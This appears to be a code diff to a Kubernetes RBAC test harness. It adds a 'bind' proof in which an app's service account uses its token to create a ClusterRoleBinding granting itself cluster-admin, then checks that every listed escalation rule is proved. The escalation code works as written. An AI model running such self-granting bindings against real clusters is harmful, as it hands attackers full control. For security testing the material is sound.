@@ -49,13 +49,16 @@ function mintToken(namespace: string, account: string): string {
 }
 
 /** The admin-only action that proves a credential can do anything. */
-function clusterAdminBinding(name: string): string {
+function clusterAdminBinding(
+  name: string,
+  subject = { kind: 'ServiceAccount', name: PRIZE.account, namespace: PRIZE.namespace },
+): string {
   return JSON.stringify({
     apiVersion: 'rbac.authorization.k8s.io/v1',
     kind: 'ClusterRoleBinding',
     metadata: { name },
     roleRef: { apiGroup: 'rbac.authorization.k8s.io', kind: 'ClusterRole', name: 'cluster-admin' },
-    subjects: [{ kind: 'ServiceAccount', name: PRIZE.account, namespace: PRIZE.namespace }],
+    subjects: [subject],
   });
 }
 
@@ -160,6 +163,13 @@ const PROOFS: Record<string, (app: string, token: string, proof: string) => void
       input: clusterAdminBinding(proof),
     });
   },
+
+  // Grant yourself cluster-admin. Creating this binding is both the attack and the
+  // admin-only action, since Kubernetes blocks it for anyone without "bind" or admin.
+  bind(app, token, proof) {
+    const self = { kind: 'ServiceAccount', name: app, namespace: 'market' };
+    kube(['create', '-f', '-'], { token, input: clusterAdminBinding(proof, self) });
+  },
 };
 
 /** Waits for the proof binding to appear, meaning the route reached cluster-admin. */
@@ -213,6 +223,7 @@ const expectedRules = [
   'read-secrets',
   'request-tokens',
   'impersonate',
+  'bind',
 ];
 console.log(`\nproved ${provenRules.size} of ${expectedRules.length} rules for real`);
 assert.deepEqual([...provenRules].sort(), [...expectedRules].sort(), 'every rule proved');
